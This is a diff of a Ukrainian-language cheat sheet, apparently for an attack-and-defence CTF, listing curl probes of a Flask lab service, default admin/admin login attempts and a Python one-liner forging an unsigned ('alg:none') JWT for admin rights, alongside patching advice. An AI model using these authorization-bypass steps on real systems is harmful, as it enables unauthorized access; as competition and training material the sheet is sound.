@@ -228,7 +228,7 @@ flask:{tier:1,cat:'svc',kick:'гілка · flask',title:'Flask / Python',tag:':
    {c:'curl -s "http://10.0.<G>0.10:5000/неіснуючий"',n:'Werkzeug debugger? тоді PIN'},
    {c:'curl -s http://10.0.<G>0.10:5000/api/ | python3 -m json.tool',n:'перелік ендпоінтів'},
    {c:'curl -s -X POST http://10.0.<G>0.10:5000/api/login -H "Content-Type: application/json" -d \'{"u":"admin","p":"admin"}\'',n:'дефолтні креденшели'},
-   {c:'echo "<JWT>" | cut -d. -f2 | tr \'_-\' \'/+\' | base64 -d 2>/dev/null',n:'декод payload: шукай user/role/admin'},
+   {c:'echo "<JWT>" | cut -d. -f2 | base64 -d 2>/dev/null',n:'alg:none або слабкий секрет у payload'},
   ]},
   {h:'JWT (підробка = обхід авторизації)',items:[
    {c:'python3 -c \'import jwt;print(jwt.encode({"user":"admin","role":"admin"},"",algorithm="none"))\'',n:'alg:none — викинути підпис'},
@@ -689,8 +689,6 @@ patch:{tier:4,cat:'hold',kick:'етап 4',title:'Патчити',tag:'40–55 �
   {h:'JWT / IDOR (Broken Access Control)',items:[
    {c:'jwt.decode(token, SECRET, algorithms=["HS256"])',n:'JWT: фіксований alg, НЕ none/verify=False; ротуй SECRET_KEY'},
    {c:'if obj.owner_id != current_user.id: abort(403)',n:'IDOR: перевір власника об\'єкта перед видачею'},
-   {c:'@admin_only на /admin /export /config',n:'роль на кожному маршруті, не лише прихований лінк'},
-   {c:'curl -o /dev/null -w "%{http_code}\\n" -b "session=<наша>" http://127.0.0.1/api/user/1',n:'verify: чужий id → 403, свій → 200'},
   ]},
   {h:'Ніколи (ламає скоринг)',bad:1,items:[
    {c:'chmod 000 /root/king.txt',n:'платформа не прочитає — очки не йдуть нікому'},
